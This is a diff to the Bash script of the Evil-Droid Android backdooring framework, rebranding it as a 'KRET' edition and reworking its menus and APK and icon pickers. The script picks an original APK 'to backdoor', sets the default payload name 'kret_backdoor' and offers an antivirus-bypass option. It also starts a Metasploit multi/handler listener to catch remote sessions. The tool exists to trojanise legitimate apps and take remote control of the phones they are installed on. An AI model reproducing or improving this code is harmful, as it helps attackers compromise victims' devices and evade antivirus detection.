@@ -129,17 +129,23 @@ spinlong ()
     done
 }
 
+# Cleanup function to be called on exit
+cleanup_and_exit() {
+    apache_svc_stop
+    postgresql_stop
+}
+
 # detect ctrl+c exiting
 trap ctrl_c INT
 ctrl_c() {
     clear
     echo -e $red"[*] (Ctrl + C ) Detected, Trying To Exit... "
     echo -e $red"[*] Stopping Services... "
-    apache_svc_stop
-    postgresql_stop
+    cleanup_and_exit
     sleep 1
     echo ""
-    echo -e $yellow"[*] Thanks For Using Evil-Droid  :)"
+    echo -e $yellow"[*] Thanks For Using KRET Evil-Droid Framework  :)"
+    echo -e $cyan"[*] Stay Anonymous, Stay Safe - KRET"
     exit 1
 }
 
@@ -316,44 +322,54 @@ if [ ! -d "$directory" ]; then
 fi
 
 echo -e $red "╔────────────────────────────────────────────────╗"
-echo -e $red "|    Evil-Droid Framework $ver - Tech Sky - SRT  |"
-echo -e $red "|     Subscribe To Tech Sky - Ethical Hacking    |"
+echo -e $red "|    Evil-Droid Framework $ver - KRET Edition    |"
+echo -e $red "|         KRET - Android Penetration Testing     |"
 echo -e $red "┖────────────────────────────────────────────────┙"
 
 #function ascii banner
 function print_ascii_art {
-echo -e $lightgreen "             .           .           "          
-echo -e $lightgreen "             M.          .M          "     
-echo -e $lightgreen "              MMMMMMMMMMM.           "     
-echo -e $lightgreen "           .MMM\MMMMMMM/MMM.         "     
-echo -e $lightgreen "          .MMM.7MMMMMMM.7MMM.        "     
-echo -e $lightgreen "         .MMMMMMMMMMMMMMMMMMM        "     
-echo -e $lightgreen "         MMMMMMM.......MMMMMMM       "     
-echo -e $lightgreen "         MMMMMMMMMMMMMMMMMMMMM       "     
-echo -e $lightgreen "    MMMM MMMMMMMMMMMMMMMMMMMMM MMMM  "   
-echo -e $lightgreen "   dMMMM.MMMMMMMMMMMMMMMMMMMMM.MMMMD "   
-echo -e $lightgreen "   dMMMM.MMMMMMMMMMMMMMMMMMMMM.MMMMD "   
-echo -e $lightgreen "   dMMMM.MMMMMMMMMMMMMMMMMMMMM.MMMMD "   
-echo -e $lightgreen "   dMMMM.MMMMMMMMMMMMMMMMMMMMM.MMMMD "   
-echo -e $lightgreen "   dMMMM.MMMMMMMMMMMMMMMMMMMMM.MMMMD "   
-echo -e $lightgreen "   dMMMM.MMMMMMMMMMMMMMMMMMMMM.MMMMD "   
-echo -e $lightgreen "   dMMMM.MMMMMMMMMMMMMMMMMMMMM.MMMMD "   
-echo -e $lightgreen "    MMM8 MMMMMMMMMMMMMMMMMMMMM 8MMM  "   
-echo -e $lightgreen "         MMMMMMMMMMMMMMMMMMMMM       "   
-echo -e $lightgreen "         MMMMMMMMMMMMMMMMMMMMM       "   
-echo -e $lightgreen "             MMMMM   MMMMM  $ver     "   
-echo -e $lightgreen "             MMMMM   MMMMM           "   
-echo -e $lightgreen "             MMMMM   MMMMM           "   
-echo -e $lightgreen "             MMMMM   MMMMM           "   
-echo -e $lightgreen "             .MMM.   .MMM.           " 
-echo -e $lightgreen "     Mascerano Bachir - Dev-labs     "
-echo -e $lightgreen "  Tech Sky - Security Research Team     "                                 
+echo -e $lightgreen "             .           .           "
+echo -e $lightgreen "             M.          .M          "
+echo -e $lightgreen "              MMMMMMMMMMM.           "
+echo -e $lightgreen "           .MMM\MMMMMMM/MMM.         "
+echo -e $lightgreen "          .MMM.7MMMMMMM.7MMM.        "
+echo -e $lightgreen "         .MMMMMMMMMMMMMMMMMMM        "
+echo -e $lightgreen "         MMMMMMM.......MMMMMMM       "
+echo -e $lightgreen "         MMMMMMMMMMMMMMMMMMMMM       "
+echo -e $lightgreen "    MMMM MMMMMMMMMMMMMMMMMMMMM MMMM  "
+echo -e $lightgreen "   dMMMM.MMMMMMMMMMMMMMMMMMMMM.MMMMD "
+echo -e $lightgreen "   dMMMM.MMMMMMMMMMMMMMMMMMMMM.MMMMD "
+echo -e $lightgreen "   dMMMM.MMMMMMMMMMMMMMMMMMMMM.MMMMD "
+echo -e $lightgreen "   dMMMM.MMMMMMMMMMMMMMMMMMMMM.MMMMD "
+echo -e $lightgreen "   dMMMM.MMMMMMMMMMMMMMMMMMMMM.MMMMD "
+echo -e $lightgreen "   dMMMM.MMMMMMMMMMMMMMMMMMMMM.MMMMD "
+echo -e $lightgreen "   dMMMM.MMMMMMMMMMMMMMMMMMMMM.MMMMD "
+echo -e $lightgreen "    MMM8 MMMMMMMMMMMMMMMMMMMMM 8MMM  "
+echo -e $lightgreen "         MMMMMMMMMMMMMMMMMMMMM       "
+echo -e $lightgreen "         MMMMMMMMMMMMMMMMMMMMM       "
+echo -e $lightgreen "             MMMMM   MMMMM  $ver     "
+echo -e $lightgreen "             MMMMM   MMMMM           "
+echo -e $lightgreen "             MMMMM   MMMMM           "
+echo -e $lightgreen "             MMMMM   MMMMM           "
+echo -e $lightgreen "             .MMM.   .MMM.           "
+echo ""
+echo -e $red "  ██╗  ██╗██████╗ ███████╗████████╗"
+echo -e $red "  ██║ ██╔╝██╔══██╗██╔════╝╚══██╔══╝"
+echo -e $red "  █████╔╝ ██████╔╝█████╗     ██║   "
+echo -e $red "  ██╔═██╗ ██╔══██╗██╔══╝     ██║   "
+echo -e $red "  ██║  ██╗██║  ██║███████╗   ██║   "
+echo -e $red "  ╚═╝  ╚═╝╚═╝  ╚═╝╚══════╝   ╚═╝   "
+echo ""
+echo -e $cyan "    ┏━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━┓"
+echo -e $cyan "    ┃   Android Hacking & Pentesting Tool   ┃"
+echo -e $cyan "    ┃      Customized by KRET Hacky         ┃"
+echo -e $cyan "    ┗━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━┛"
 }
 
 #function lhost
 function get_lhost() 
 {
-    LHOST=$(zenity --title="☢ SET LHOST ☢" --text "Your-Local-ip: $lanip ; Your-Public-ip: $publicip" --entry-text "$lanip" --entry --width 300 2> /dev/null)
+    LHOST=$(zenity --title="☢ KRET - SET LHOST ☢" --text "Your-Local-ip: $lanip ; Your-Public-ip: $publicip" --entry-text "$lanip" --entry --width 300 2> /dev/null)
     if [ -z "$LHOST" ]; then
         echo -e $red "[ ✗ ] LHOST not specified, using default: $lanip"
         LHOST="$lanip"
@@ -363,7 +379,7 @@ function get_lhost()
 #function lport
 function get_lport() 
 {
-    LPORT=$(zenity --title="☢ SET LPORT ☢" --text "example: 4444" --entry-text "4444" --entry --width 300 2> /dev/null)
+    LPORT=$(zenity --title="☢ KRET - SET LPORT ☢" --text "example: 4444" --entry-text "4444" --entry --width 300 2> /dev/null)
     if [ -z "$LPORT" ]; then
         echo -e $red "[ ✗ ] LPORT not specified, using default: 4444"
         LPORT="4444"
@@ -392,7 +408,7 @@ function get_payload1()
 #function name
 function payload_name()
 {
-    apk_name=$(zenity --title "☢ PAYLOAD NAME ☢" --text "example: evilapk" --entry --entry-text "evilapk" --width 300 2> /dev/null)
+    apk_name=$(zenity --title "☢ KRET - PAYLOAD NAME ☢" --text "example: kret_backdoor" --entry --entry-text "kret_backdoor" --width 300 2> /dev/null)
     if [ -z "$apk_name" ]; then
         echo -e $red "[ ✗ ] APK name not specified, using default: evilapk"
         apk_name="evilapk"
@@ -402,21 +418,99 @@ function payload_name()
 #function original apk
 function orig_apk()
 {
-    orig=$(zenity --title "☢ ORIGINAL APK ☢" --filename="$path" --file-selection --file-filter "*.apk" --text "chose the original (apk)" 2> /dev/null)
-    if [ -z "$orig" ] || [ ! -f "$orig" ]; then
-        echo -e $red "[ ✗ ] No original APK selected or file doesn't exist"
+    # Make sure testapks directory exists
+    if [ ! -d "$path/testapks" ]; then
+        echo -e $red "[ ✗ ] testapks directory not found at $path/testapks"
         return 1
     fi
+
+    echo -e $cyan ""
+    echo "╔════════════════════════════════════════════════╗"
+    echo "║        SELECT ORIGINAL APK TO BACKDOOR         ║"
+    echo "╚════════════════════════════════════════════════╝"
+    echo ""
+
+    # List all APK files in testapks directory
+    local apk_files=()
+    local count=1
+
+    while IFS= read -r -d '' file; do
+        apk_files+=("$file")
+        echo -e $green "[$count] $(basename "$file")"
+        ((count++))
+    done < <(find "$path/testapks" -maxdepth 1 -name "*.apk" -type f -print0 2>/dev/null)
+
+    # Add option to browse for custom APK
+    echo -e $yellow "[c] Browse for custom APK file"
+    echo -e $red "[x] Cancel"
+    echo ""
+
+    if [ ${#apk_files[@]} -eq 0 ]; then
+        echo -e $red "[ ✗ ] No APK files found in testapks directory"
+        echo -e $yellow "[ ! ] Place your APK files in: $path/testapks/"
+        return 1
+    fi
+
+    while true; do
+        read -p "$(echo -e $white'[?] Select option: ')" choice
+
+        if [[ "$choice" == "x" ]] || [[ "$choice" == "X" ]]; then
+            echo -e $red "[ ✗ ] Operation cancelled by user"
+            return 1
+        elif [[ "$choice" == "c" ]] || [[ "$choice" == "C" ]]; then
+            # Use file browser for custom APK
+            echo -e $yellow "[*] Opening file browser..."
+            if [ -n "$SUDO_USER" ]; then
+                orig=$(sudo -u "$SUDO_USER" DISPLAY="$DISPLAY" /usr/bin/zenity --title "☢ ORIGINAL APK ☢" --file-selection --file-filter "*.apk" --text "Choose the original APK to backdoor" 2>&1)
+            else
+                orig=$(/usr/bin/zenity --title "☢ ORIGINAL APK ☢" --file-selection --file-filter "*.apk" --text "Choose the original APK to backdoor" 2>&1)
+            fi
+            if [ -z "$orig" ] || [ ! -f "$orig" ]; then
+                echo -e $red "[ ✗ ] No valid APK selected"
+                return 1
+            fi
+            break
+        elif [[ "$choice" =~ ^[0-9]+$ ]] && [ "$choice" -ge 1 ] && [ "$choice" -le ${#apk_files[@]} ]; then
+            orig="${apk_files[$((choice-1))]}"
+            break
+        else
+            echo -e $red "[ ✗ ] Invalid choice. Try again."
+        fi
+    done
+
+    if [ ! -f "$orig" ]; then
+        echo -e $red "[ ✗ ] Selected file does not exist: $orig"
+        return 1
+    fi
+
+    echo -e $green "[ ✔ ] Selected APK: $(basename "$orig")"
+    echo -e $blue "[ ℹ ] Full path: $orig"
 }
 
 #function change icon
 function change_icon()
 {
-    iconos=$(zenity --title "☢ CHOOSE ICON ☢" --filename="$path" --file-selection --file-filter "*.png" --text "chose your own icon." 2> /dev/null)
-    if [ -z "$iconos" ] || [ ! -f "$iconos" ]; then
-        echo -e $red "[ ✗ ] No icon selected or file doesn't exist"
+    echo -e $yellow "[*] Opening file browser to select icon..."
+
+    # Run zenity as the original user (much faster than running as root)
+    if [ -n "$SUDO_USER" ]; then
+        iconos=$(sudo -u "$SUDO_USER" DISPLAY="$DISPLAY" /usr/bin/zenity --title "☢ CHOOSE ICON ☢" --filename="$path/icons/" --file-selection --file-filter "*.png" --text "chose your own icon." 2>&1)
+    else
+        iconos=$(/usr/bin/zenity --title "☢ CHOOSE ICON ☢" --filename="$path/icons/" --file-selection --file-filter "*.png" --text "chose your own icon." 2>&1)
+    fi
+    local result=$?
+
+    if [ $result -ne 0 ] || [ -z "$iconos" ]; then
+        echo -e $red "[ ✗ ] No icon selected or operation cancelled"
         return 1
     fi
+
+    if [ ! -f "$iconos" ]; then
+        echo -e $red "[ ✗ ] Selected file does not exist: $iconos"
+        return 1
+    fi
+
+    echo -e $green "[ ✔ ] Selected icon: $iconos"
 }
 
 #function generate payload
@@ -884,7 +978,7 @@ function quests()
 #function listeners
 function listener()
 {
-    xterm -T "EVIL-DROID MULTI/HANDLER" -fa monaco -fs 10 -bg black -e "msfconsole -x 'use multi/handler; set LHOST $LHOST; set LPORT $LPORT; set PAYLOAD $PAYLOAD; exploit'"
+    xterm -T "EVIL-DROID MULTI/HANDLER" -fa monaco -fs 10 -bg black -fg white -e "msfconsole -x 'use multi/handler; set LHOST $LHOST; set LPORT $LPORT; set PAYLOAD $PAYLOAD; exploit'"
 }
 
 #function clone site
@@ -981,19 +1075,21 @@ function clean()
 }
 
 # Enhanced startup with better error handling
-start=$(zenity --question --title="☢ Evil-Droid Framework ☢" --text "Execute framework and Services?" --width 270 2> /dev/null)
+start=$(zenity --question --title="☢ KRET Evil-Droid Framework ☢" --text "Execute KRET Framework and Services?" --width 270 2> /dev/null)
 if [ "$?" -eq "0" ]; then
     apache_svc_start
     postgresql_start
 else
     clear
     echo ""
-    echo -e $lightgreen "╔──────────────────────────────────────────────╗"
-    echo -e $lightgreen "|           Original: Mascerano Bachir         |"
-    echo -e $lightgreen "|      Evil-Droid Framework $ver - Enhanced    |"
-    echo -e $lightgreen "|           Enhanced by: Tech Sky - SRT        |"
-    echo -e $lightgreen "|        Improved Dependencies & Features      |"
-    echo -e $lightgreen "┖──────────────────────────────────────────────┙"
+    echo -e $red "╔══════════════════════════════════════════════╗"
+    echo -e $red "║                                              ║"
+    echo -e $red "║    KRET Evil-Droid Framework $ver           ║"
+    echo -e $red "║                                              ║"
+    echo -e $red "║         Customized by: KRET Hacky            ║"
+    echo -e $red "║      Android Penetration Testing Suite      ║"
+    echo -e $red "║                                              ║"
+    echo -e $red "╚══════════════════════════════════════════════╝"
     echo ""
     apache_svc_stop
     postgresql_stop
@@ -1009,17 +1105,19 @@ function main()
     do
         print_ascii_art
         echo -e $green ""
-        echo "╔──────────────────────────────────────────────╗"
-        echo "|          Evil-Droid Framework $ver           |"
-        echo "|      Hack & Remote android platform          |"
-        echo "┖──────────────────────────────────────────────┙"
-        echo "[1] APK MSF                                     "
-        echo "[2] BACKDOOR APK ORIGINAL (OLD)                 "
-        echo "[3] BACKDOOR APK ORIGINAL (NEW)                 "
-        echo "[4] BYPASS AV APK (ICON CHANGE)                 "
-        echo "[5] START LISTENER                              "
-        echo "[c] CLEAN                                       "
-        echo "[q] QUIT                                        "
+        echo "╔══════════════════════════════════════════════╗"
+        echo "║        KRET Evil-Droid Framework $ver        ║"
+        echo "║      Android Hacking & Remote Access         ║"
+        echo "║           Powered by KRET Hacky              ║"
+        echo "╚══════════════════════════════════════════════╝"
+        echo -e $yellow "[1] APK MSF - Generate Standalone Payload      "
+        echo -e $yellow "[2] BACKDOOR APK ORIGINAL (OLD Method)         "
+        echo -e $yellow "[3] BACKDOOR APK ORIGINAL (NEW Method)         "
+        echo -e $yellow "[4] BYPASS AV APK (Advanced Evasion)           "
+        echo -e $yellow "[5] START LISTENER - Multi/Handler             "
+        echo -e $cyan "[c] CLEAN - Remove Generated Files             "
+        echo -e $red "[q] QUIT - Exit KRET Framework                 "
+        echo ""
         read -p "[?] Select>: " option
         echo
         
@@ -1050,18 +1148,24 @@ function main()
                 payload_name
                 get_payload
                 echo
-                orig_apk
+                # Call orig_apk and check if it succeeded
+                if ! orig_apk; then
+                    echo -e $red "[!] APK selection failed. Returning to main menu..."
+                    sleep 2
+                    clear
+                    continue
+                fi
                 echo
                 spinlong
                 up_apktool
                 embed_payload
-                echo 
+                echo
                 mv "$apk_name.apk" "$path/evilapk" > /dev/null 2>&1
                 error
                 sleep 2
                 echo ""
                 zenity --title "☢ EVIL-DROID ☢" --info --text "BACKDOORED APK : $path/evilapk/$apk_name.apk " --width 400 > /dev/null 2>&1
-                atkv 
+                atkv
                 echo
                 ;;
             3)  echo -e $lightgreen "[✔] BACKDOOR APK ORIGINAL (NEW)"
@@ -1072,7 +1176,13 @@ function main()
                 payload_name
                 get_payload
                 echo
-                orig_apk
+                # Call orig_apk and check if it succeeded
+                if ! orig_apk; then
+                    echo -e $red "[!] APK selection failed. Returning to main menu..."
+                    sleep 2
+                    clear
+                    continue
+                fi
                 echo
                 spinlong
                 gen_payload
@@ -1084,13 +1194,13 @@ function main()
                 spinlong
                 apk_comp1
                 sign
-                echo 
+                echo
                 mv "$apk_name.apk" "$path/evilapk" > /dev/null 2>&1
                 error
                 sleep 2
                 echo ""
                 zenity --title "☢ EVIL-DROID ☢" --info --text "BACKDOORED APK : $path/evilapk/$apk_name.apk " --width 400 > /dev/null 2>&1
-                atkv 
+                atkv
                 echo
                 ;;
             4)  echo -e $lightgreen "[✔] BYPASS AV APK"
